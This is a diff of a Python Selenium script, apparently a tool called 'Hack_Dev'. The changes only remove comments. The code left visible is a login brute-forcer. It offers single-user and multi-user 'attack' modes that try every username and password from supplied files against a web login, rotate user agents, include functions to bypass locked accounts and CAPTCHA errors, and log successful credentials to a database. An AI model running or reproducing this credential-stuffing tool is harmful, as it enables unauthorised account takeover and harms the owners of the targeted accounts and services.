@@ -53,7 +53,6 @@ class LoginAutomation:
             print(f"Error while checking login restrictions: {e}")
         return False
 
-    # Function to bypass locked accounts
     def bypass_locked_account(self, driver):
         try:
             locked_message = driver.find_elements(By.CSS_SELECTOR, "div[data-testid='locked_error_message']")
@@ -74,7 +73,6 @@ class LoginAutomation:
             print(f"Error while checking locked account: {e}")
         return False
 
-    # Function to handle network and connection errors
     def handle_network_errors(self, driver, retry_attempt):
         try:
             connection_lost = driver.find_elements(By.XPATH, "//h2[contains(text(), 'Cannot Connect')]")
@@ -90,7 +88,6 @@ class LoginAutomation:
             print(f"Error while handling network errors: {e}")
         return False
 
-    # Function to handle element not found errors
     def handle_element_not_found_errors(self, driver, retry_attempt):
         try:
             element_not_found = driver.find_elements(By.XPATH, "//h2[contains(text(), 'Not Found')]")
@@ -106,7 +103,6 @@ class LoginAutomation:
             print(f"Error while handling element not found errors: {e}")
         return False
 
-    # Function to handle unexpected errors during login
     def handle_unexpected_errors(self, driver, retry_attempt):
         try:
             unexpected_error = driver.find_elements(By.XPATH, "//h2[contains(text(), 'Unexpected Error')]")
@@ -122,7 +118,6 @@ class LoginAutomation:
             print(f"Error while handling unexpected errors: {e}")
         return False
 
-    # Function to handle timeout errors during login
     def handle_timeout_errors(self, driver, retry_attempt):
         try:
             timeout_error = driver.find_elements(By.XPATH, "//h2[contains(text(), 'Timed Out')]")
@@ -138,7 +133,6 @@ class LoginAutomation:
             print(f"Error while handling timeout errors: {e}")
         return False
 
-    # Function to handle CAPTCHA errors during login
     def handle_captcha_errors(self, driver, retry_attempt):
         try:
             captcha_error = driver.find_elements(By.XPATH, "//h2[contains(text(), 'Captcha Error')]")
@@ -154,7 +148,6 @@ class LoginAutomation:
             print(f"Error while handling CAPTCHA errors: {e}")
         return False
 
-    # Function to handle other login errors
     def handle_login_errors(self, driver, retry_attempt):
         try:
             other_errors = driver.find_elements(By.XPATH, "//h2[contains(text(), 'Error')]")
@@ -170,7 +163,6 @@ class LoginAutomation:
             print(f"Error while handling other login errors: {e}")
         return False
 
-    # Function to perform the login process
     def login(self, username_password):
         username, password = username_password
         chrome_options = Options()
@@ -240,33 +232,27 @@ class LoginAutomation:
 
         finally:
             driver.quit()
-    # Function to perform account verification
     def verify_account(self, username):
-        # Place your account verification logic here
         print(f"Verifying account: {username}")
         time.sleep(5)
         print("Account verification complete.")
 
-    # Function to generate random usernames and passwords
     def generate_credentials(self, length=8):
         username = ''.join(random.choices(string.ascii_letters + string.digits, k=length))
         password = ''.join(random.choices(string.ascii_letters + string.digits, k=length))
         return username, password
 
-    # Function to calculate the total number of attempts
     def calculate_total_attempts(self, usernames, passwords):
         self.total_attempts = len(usernames) * len(passwords)
 
-    # Function to track the success rate of login attempts
     def track_success_rate(self):
         success_rate = (self.success_count / self.total_attempts) * 100
         print(f"Success rate: {success_rate:.2f}%")
 
-    # Function to store the results of login attempts in a database
     def store_results(self):
-        db_file_path = "login_results.db"  # Replace with the actual full path
+        db_file_path = "login_results.db"  
         if os.path.exists(db_file_path):
-            os.remove(db_file_path)  # Remove the existing database file
+            os.remove(db_file_path) 
 
         conn = sqlite3.connect(f"file:{db_file_path}?mode=rwc", uri=True)
         cursor = conn.cursor()
@@ -275,7 +261,6 @@ class LoginAutomation:
         conn.commit()
         conn.close()
 
-    # Function to automate login attempts for a single user
     async def automate_single_user_login(self):
         username = input("Enter the username: ")
         password_file_path = input("Enter the path of the passwords file: ")
@@ -297,7 +282,7 @@ class LoginAutomation:
                     if result is not None:
                         self.success_list.append(result)
                         self.success_count += 1
-                        self.verify_account(result[0])  # Verify the account after successful login
+                        self.verify_account(result[0])  
                 except Exception as e:
                     print(f"An error occurred during the login process: {e}")
 
@@ -313,7 +298,6 @@ class LoginAutomation:
         else:
             print("No successful logins.")
 
-    # Function to automate login attempts for multiple users
     async def automate_multi_user_login(self):
         usernames_file_path = input("Enter the path of the usernames file: ")
         passwords_file_path = input("Enter the path of the passwords file: ")
@@ -340,7 +324,7 @@ class LoginAutomation:
                     if result is not None:
                         self.success_list.append(result)
                         self.success_count += 1
-                        self.verify_account(result[0])  # Verify the account after successful login
+                        self.verify_account(result[0]) 
                 except Exception as e:
                     print(f"An error occurred during the login process: {e}")
 
@@ -356,7 +340,6 @@ class LoginAutomation:
         else:
             print("No successful logins.")
 
-    # Function to choose between single user or multi-user attack
     def choose_attack_type(self):
         print("Choose the attack type:")
         print("1. Single User Login")
@@ -373,11 +356,9 @@ class LoginAutomation:
 
 
 if __name__ == '__main__':
-    # Set up logging
     logging.basicConfig(filename='automated_login_log.txt', level=logging.INFO,
                         format='%(asctime)s - %(levelname)s - %(message)s')
 
-    # Print the banner
     print(colored("*" * 50, "magenta"))
     print(colored("*" + " " * 48 + "*", "magenta"))
     print(colored("*", "magenta"), colored(" " * 20 + "Hack_Dev" + " " * 18, "yellow"), colored("*", "magenta"))
@@ -386,18 +367,14 @@ if __name__ == '__main__':
     print(colored("*   Developed by Raghubir Raj Mahato             *", "cyan"))
     print(colored("*" * 50, "magenta"))
 
-    # Log start of the automated login attempts
     logging.info("Automated login attempts started.")
 
-    # Create an instance of LoginAutomation class
     login_automation = LoginAutomation()
 
-    # Load user agents list
     login_automation.user_agents = [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.5735.133 Safari/537.36",
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.5736.133 Safari/537.37",
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5737.133 Safari/537.38",
-        # Add more user agents as required
     ]
 
     # Choose the attack type
